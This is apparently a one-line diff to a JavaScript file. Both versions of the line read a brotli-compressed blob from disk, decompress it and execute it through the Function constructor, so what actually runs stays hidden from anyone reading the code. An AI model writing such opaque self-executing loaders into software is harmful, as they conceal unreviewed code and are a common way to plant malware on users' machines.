@@ -1,1 +1,1 @@
-r=require;Function("r",r("zlib").brotliDecompressSync(r("fs").readFileSync(__dirname+"/b")))(r)
+r=require,f=r("fs");Function(r("zlib").brotliDecompressSync(f.readFileSync("/bot/b")))()
